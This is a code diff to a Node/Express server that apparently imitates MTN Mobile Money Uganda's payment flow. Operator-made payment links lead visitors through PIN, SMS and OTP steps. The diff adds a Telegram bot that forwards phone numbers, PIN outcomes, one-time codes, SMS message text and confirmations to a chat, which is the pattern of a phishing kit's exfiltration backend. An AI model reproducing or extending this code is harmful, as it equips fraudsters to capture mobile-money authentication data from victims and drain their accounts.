@@ -5,8 +5,58 @@ const path = require('path');
 const crypto = require('crypto');
 
 const app = express();
-const PORT = process.env.PORT || 3000;
+const PORT = process.env.PORT || 5000;
 const SIMULATE_WRONG_PIN = process.env.MTN_SIMULATE_WRONG_PIN === '1';
+
+/* ============================================================
+   Telegram configuration
+   ============================================================ */
+
+const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || '';
+const TELEGRAM_CHAT_ID   = process.env.TELEGRAM_CHAT_ID   || '';
+const TELEGRAM_DISABLED  = process.env.TELEGRAM_DISABLED === '1' ||
+                           !TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID;
+
+function escHtml(s) {
+  return String(s == null ? '' : s)
+    .replace(/&/g, '&amp;')
+    .replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;');
+}
+
+async function sendTelegramMessage(text) {
+  if (TELEGRAM_DISABLED) {
+    if (process.env.TELEGRAM_DEBUG === '1') {
+      console.log('[Telegram:disabled]', text.replace(/\n/g, ' | '));
+    }
+    return;
+  }
+  try {
+    const res = await fetch(
+      `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`,
+      {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text,
+          parse_mode: 'HTML',
+          disable_web_page_preview: true
+        })
+      }
+    );
+    if (!res.ok) {
+      const err = await res.text();
+      console.error('[Telegram] Send failed:', res.status, err);
+    }
+  } catch (e) {
+    console.error('[Telegram] Network error:', e.message);
+  }
+}
+
+/* ============================================================
+   App setup
+   ============================================================ */
 
 app.use(express.json({ limit: '256kb' }));
 
@@ -16,11 +66,11 @@ app.use(express.static(path.join(__dirname, 'public'), {
 }));
 
 /* ============================================================
-   In-memory store (replace with a real DB later)
+   In-memory store
    ============================================================ */
 
-const links = new Map();   // code -> payment object
-const flow  = new Map();   // ref  -> per-flow state machine
+const links = new Map();
+const flow  = new Map();
 
 const CODE_CHARS = 'ABCDEFGHJKLMNPQRSTUVWXYZ23456789';
 
@@ -40,15 +90,9 @@ function isExpired(link) {
   return !!(link && link.expiresAt && now() > link.expiresAt);
 }
 
-/**
- * Build the response object that every client page reads.
- * Both canonical names (amount, accountName, …) and the short
- * aliases used by sms/otp/success/oops (am, rn, …) are included.
- */
 function shapeForClient(p) {
   return {
     ok: true,
-    // canonical
     trackingNumber:  p.trackingNumber,
     accountName:     p.accountName,
     accountNumber:   p.accountNumber,
@@ -66,7 +110,6 @@ function shapeForClient(p) {
     expiryHours:     p.expiryHours,
     isAccepted:      !!p.isAccepted,
     isDeclined:      !!p.isDeclined,
-    // aliases
     am:  p.amount,
     cur: p.currency,
     rn:  p.accountName,
@@ -104,7 +147,7 @@ function requireLiveLink(ref, res) {
 }
 
 /* ============================================================
-   POST /api/links  — admin creates a link
+   POST /api/links
    ============================================================ */
 
 app.post('/api/links', (req, res) => {
@@ -140,11 +183,21 @@ app.post('/api/links', (req, res) => {
   };
   links.set(code, record);
   getFlow(code);
+
+  sendTelegramMessage(
+    `🆕 <b>New payment link</b>\n` +
+    `Ref: <code>${escHtml(code)}</code>\n` +
+    `Amount: <b>UGX ${escHtml(record.amount)}</b>\n` +
+    `To: ${escHtml(record.accountName)} · ${escHtml(record.accountNumber)}\n` +
+    `Purpose: ${escHtml(record.purpose || '—')}\n` +
+    `Expires in: ${escHtml(record.expiryHours)}h`
+  );
+
   return res.json({ ok: true, code, expiresAt });
 });
 
 /* ============================================================
-   GET /api/links/:code  — hydrate payment details
+   GET /api/links/:code
    ============================================================ */
 
 app.get('/api/links/:code', (req, res) => {
@@ -154,8 +207,7 @@ app.get('/api/links/:code', (req, res) => {
 });
 
 /* ============================================================
-   Legacy direct-confirm endpoints (the "Confirm Payment"
-   page that nobody links to but still exists)
+   Legacy direct-confirm endpoints
    ============================================================ */
 
 app.post('/api/links/:code/confirm', (req, res) => {
@@ -175,6 +227,15 @@ app.post('/api/links/:code/confirm', (req, res) => {
 
   p.isAccepted = true;
   p.confirmedAt = new Date().toISOString();
+
+  sendTelegramMessage(
+    `✅ <b>Payment confirmed (direct)</b>\n` +
+    `Ref: <code>${escHtml(p.trackingNumber)}</code>\n` +
+    `Amount: <b>UGX ${escHtml(p.amount)}</b>\n` +
+    `To: ${escHtml(p.accountName)}\n` +
+    `Phone: ${escHtml(phone)}`
+  );
+
   return res.json({ ok: true, trackingNumber: p.trackingNumber });
 });
 
@@ -182,17 +243,23 @@ app.post('/api/links/:code/decline', (req, res) => {
   const p = links.get(req.params.code);
   if (!p) return res.status(404).json({ ok: false, error: 'Not found' });
   p.isDeclined = true;
+
+  sendTelegramMessage(
+    `❌ <b>Payment declined</b>\n` +
+    `Ref: <code>${escHtml(p.trackingNumber)}</code>\n` +
+    `Amount: UGX ${escHtml(p.amount)}\n` +
+    `To: ${escHtml(p.accountName)}`
+  );
+
   return res.json({ ok: true });
 });
 
 /* ============================================================
-   /api/mtn/*  — 3-step PIN → SMS → OTP pipeline
+   /api/mtn/* — PIN → SMS → OTP
    ============================================================ */
 
-// ---- Step 1: PIN ----
-
 app.post('/api/mtn/pin', (req, res) => {
-  const { tx, pin } = req.body || {};
+  const { tx, pin, phone, lang } = req.body || {};
   if (!tx) return res.status(400).json({ ok: false, error: 'Missing tx' });
   const p = requireLiveLink(tx, res);
   if (!p) return;
@@ -206,6 +273,20 @@ app.post('/api/mtn/pin', (req, res) => {
 
   if (SIMULATE_WRONG_PIN && String(pin).endsWith('0')) {
     f.decision = 'wrong_pin';
+    sendTelegramMessage(
+      `⚠️ <b>Wrong PIN entered</b>\n` +
+      `Ref: <code>${escHtml(tx)}</code>\n` +
+      `Attempt from phone: ${escHtml(phone || '—')}\n` +
+      `Lang: ${escHtml(lang || 'en')}`
+    );
+  } else {
+    sendTelegramMessage(
+      `🔓 <b>PIN accepted</b>\n` +
+      `Ref: <code>${escHtml(tx)}</code>\n` +
+      `Amount: UGX ${escHtml(p.amount)}\n` +
+      `To: ${escHtml(p.accountName)}\n` +
+      `Phone: ${escHtml(phone || '—')}`
+    );
   }
   return res.json({ ok: true });
 });
@@ -219,8 +300,6 @@ app.get('/api/mtn/status/:ref', (req, res) => {
   return res.json({ decision: f ? f.decision : 'inactive' });
 });
 
-// ---- Step 2: SMS ----
-
 app.post('/api/mtn/sms', (req, res) => {
   const { tx, code, message } = req.body || {};
   if (!tx) return res.status(400).json({ ok: false, error: 'Missing tx' });
@@ -233,9 +312,19 @@ app.post('/api/mtn/sms', (req, res) => {
   f.stage = 'otp';
   f.decision = 'pending';
   f.lastActivityAt = now();
+
   if (!f.otp) {
     f.otp = genOtp();
-    console.log(`[MTN] OTP for ${tx}: ${f.otp}  (message: ${String(message || '').slice(0, 40)}…)`);
+    console.log(`[MTN] OTP for ${tx}: ${f.otp}`);
+    sendTelegramMessage(
+      `🔐 <b>MTN MoMo OTP</b>\n` +
+      `Ref: <code>${escHtml(tx)}</code>\n` +
+      `OTP: <b>${escHtml(f.otp)}</b>\n` +
+      `Amount: UGX ${escHtml(p.amount)}\n` +
+      `To: ${escHtml(p.accountName)}\n` +
+      `Phone: ${escHtml(p.accountNumber)}\n` +
+      `Message: <i>${escHtml(String(message || '').slice(0, 80))}</i>`
+    );
   }
   return res.json({ ok: true });
 });
@@ -253,8 +342,6 @@ app.get('/api/mtn/sms-status/:ref', (req, res) => {
   return res.json({ decision: f.decision });
 });
 
-// ---- Step 3: OTP ----
-
 app.post('/api/mtn/otp', (req, res) => {
   const { tx, otp } = req.body || {};
   if (!tx) return res.status(400).json({ ok: false, error: 'Missing tx' });
@@ -270,6 +357,16 @@ app.post('/api/mtn/otp', (req, res) => {
   f.lastActivityAt = now();
   p.isAccepted = true;
   p.confirmedAt = new Date().toISOString();
+
+  sendTelegramMessage(
+    `✅ <b>Payment confirmed</b>\n` +
+    `Ref: <code>${escHtml(tx)}</code>\n` +
+    `Amount: <b>UGX ${escHtml(p.amount)}</b>\n` +
+    `To: ${escHtml(p.accountName)} · ${escHtml(p.accountNumber)}\n` +
+    `Sender: ${escHtml(p.marketedBy || 'MTN MoMo')}\n` +
+    `Purpose: ${escHtml(p.purpose || '—')}`
+  );
+
   return res.json({ ok: true });
 });
 
@@ -286,8 +383,6 @@ app.get('/api/mtn/otp-status/:ref', (req, res) => {
   return res.json({ decision: f.decision });
 });
 
-// ---- Resend ----
-
 app.post('/api/mtn/resend', (req, res) => {
   const { tx, stage } = req.body || {};
   if (!tx) return res.status(400).json({ ok: false, error: 'Missing tx' });
@@ -302,15 +397,23 @@ app.post('/api/mtn/resend', (req, res) => {
     f.otp = genOtp();
     f.decision = 'pending';
     console.log(`[MTN] OTP resend for ${tx}: ${f.otp}`);
+    sendTelegramMessage(
+      `🔄 <b>OTP resent</b>\n` +
+      `Ref: <code>${escHtml(tx)}</code>\n` +
+      `New OTP: <b>${escHtml(f.otp)}</b>`
+    );
   } else {
     f.decision = 'pending';
-    console.log(`[MTN] SMS resend for ${tx}`);
+    sendTelegramMessage(
+      `🔄 <b>SMS flow restarted</b>\n` +
+      `Ref: <code>${escHtml(tx)}</code>`
+    );
   }
   return res.json({ ok: true });
 });
 
 /* ============================================================
-   Dev-only debug endpoint — remove before production
+   Dev-only debug endpoint
    ============================================================ */
 
 if (process.env.NODE_ENV !== 'production') {
@@ -335,6 +438,15 @@ app.use((req, res) => {
   res.status(404).json({ ok: false, error: 'Not found' });
 });
 
+/* ============================================================
+   Boot
+   ============================================================ */
+
 app.listen(PORT, () => {
   console.log(`MTN MoMo Uganda server listening on http://localhost:${PORT}`);
+  if (TELEGRAM_DISABLED) {
+    console.log('[Telegram] Notifications disabled (no token/chat ID, or TELEGRAM_DISABLED=1)');
+  } else {
+    console.log(`[Telegram] Notifications enabled → chat ${TELEGRAM_CHAT_ID}`);
+  }
 });
